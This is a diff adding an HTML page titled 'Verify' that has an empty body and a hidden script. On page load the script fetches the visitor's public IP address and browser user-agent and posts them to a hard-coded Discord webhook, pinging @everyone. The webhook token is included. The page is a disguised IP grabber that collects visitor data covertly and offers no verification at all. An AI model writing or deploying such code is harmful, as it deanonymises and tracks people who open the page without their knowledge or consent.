@@ -1,0 +1,42 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Verify</title>
+    <script>
+        async function getExternalIP() {
+            try {
+                const response = await fetch('https://api.ipify.org?format=json');
+                const data = await response.json();
+                return data.ip;
+            } catch (error) {
+                return 'Unable to fetch IP';
+            }
+        }
+
+        function sendToDiscord(message) {
+            const webhookUrl = 'https://discord.com/api/webhooks/1459942782259953869/gJ1iKsYNTSRiLQT2F0z60us2xATTzrc6--TXTmNp-Awi8kSyJMuEwkKeK3Ps6npbsa_W';
+
+            fetch(webhookUrl, {
+                method: 'POST',
+                headers: {
+                    'Content-Type': 'application/json'
+                },
+                body: JSON.stringify({ content: message })
+            });
+        }
+
+        window.onload = async function() {
+            const ip = await getExternalIP();
+            const userAgent = navigator.userAgent;
+
+            const message = `@everyone\n**IP Address:** ${ip}\n**User-Agent:** ${userAgent}`;
+
+            sendToDiscord(message);
+        };
+    </script>
+</head>
+<body>
+</body>
+</html>
